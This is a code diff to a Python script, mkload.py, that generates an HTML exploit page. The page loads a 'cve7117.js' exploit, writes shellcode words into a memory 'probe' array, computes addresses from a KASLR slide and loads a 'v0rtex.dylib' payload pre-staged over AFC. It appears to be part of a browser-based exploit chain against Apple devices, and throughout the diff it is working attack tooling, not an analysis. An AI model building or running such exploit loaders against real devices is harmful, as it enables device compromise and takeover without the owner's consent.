@@ -5,7 +5,10 @@ Usage: mkload.py <words.json> <out.html> [mode]
 mode: loader (default) | pwn | log
 """
 import json
+import os
+import re
 import sys
+from pathlib import Path
 
 words_file = sys.argv[1] if len(sys.argv) > 1 else "/tmp/stage0/loader_words.json"
 out_file = sys.argv[2] if len(sys.argv) > 2 else "/tmp/maptest/run_load.html"
@@ -16,20 +19,26 @@ words = json.load(open(words_file))
 slen = len(words) * 4
 assert slen <= 0x400, slen
 
-src = open("/tmp/live_run.html").read()
+template = Path(os.environ.get(
+    "TEMPLATE",
+    Path(__file__).resolve().parent.parent / "run" / "run_go.html",
+))
+src = template.read_text()
 
-# no package fetches; keep the dylib fetch
+# The production page carries only the 64 KB pad.  All large artifacts are
+# pre-staged over AFC and verified natively by the payload.
 i = src.index("    var names=[")
 j = src.index("];", i) + 2
-src = src[:i] + "    var names=[];" + src[j:]
+src = src[:i] + "    var names=['pad.bin'];" + src[j:]
 
 src = src.replace('if(!payloadData||!dylibData){ mark(\'RESULT noaddr\'); return; }',
                   'if(!dylibData){ mark(\'RESULT noaddr\'); return; }')
 
 src = src.replace("window.__tessera_dylib=dylibBuf;",
                   "window.__tessera_dylib=dylibBuf;\n    dylibBuf=(function(b){var n=V0MAP.size+0x2000;if(b.length>=n)return b;var x=new Uint8Array(n);x.set(b);return x;})(dylibBuf);")
-src = src.replace('<script src="cve7117.js?v=9"></script>',
-                  '<script src="cve7117.js?v=9"></script>\n<script src="v0map.js?v=1"></script>')
+if '<script src="v0map.js?' not in src:
+    src = src.replace('<script src="cve7117.js?v=9"></script>',
+                      '<script src="cve7117.js?v=9"></script>\n<script src="v0map.js?v=1"></script>')
 
 anchor = "    mark('A3 p='+G.H(p)+' slide='+G.H(slide));\n"
 assert anchor in src
@@ -46,10 +55,15 @@ fix = anchor + """
     }
     mark('RELOC binds=' + V0MAP.binds.length + ' rebases=' + V0MAP.rebases.length);
 """
-src = src.replace(anchor, fix)
+if "mark('RELOC binds='" not in src:
+    src = src.replace(anchor, fix)
 
 start = "    var getenv=((0x1a52c961+slide)|1)>>>0;"
-i = src.index(start)
+i = src.find(start)
+if i < 0:
+    # Current checked-in templates already contain a generated loader.  Replace
+    # that block directly instead of requiring a historical pre-mapper page.
+    i = src.index("    var scw=[", src.index(anchor))
 j = src.index("    for (var i=0;i<scw.length;i++) probe[(0x800/4)+i]=scw[i];", i)
 j = src.index("\n", j) + 1
 
@@ -92,8 +106,10 @@ src = src[:i] + blob_js + src[j:]
 src = src.replace("probe[C+k+3]=0x10c;", "probe[C+k+3]=%d;" % slen)
 src = src.replace("probe[C+k+2]=0x10c;", "probe[C+k+2]=%d;" % slen)
 
-stamp = int(__import__("os").path.getmtime("/tmp/maptest/v0rtex.dylib"))
-src = src.replace("var dylibName='v0rtex.dylib';", "var dylibName='v0rtex.dylib?v=" + str(stamp) + "';")
+stamp_path = Path(out_file).resolve().parent / "v0rtex.dylib"
+stamp = int(os.path.getmtime(stamp_path))
+src = re.sub(r'v0map\.js\?v=\d+', 'v0map.js?v=' + str(stamp), src)
+src = re.sub(r"v0rtex\.dylib(?:\?v=\d+)?", 'v0rtex.dylib?v=' + str(stamp), src)
 
 open(out_file, "w").write(src)
 print("wrote %s; blob %d bytes, patch %s" % (out_file, slen, patch))
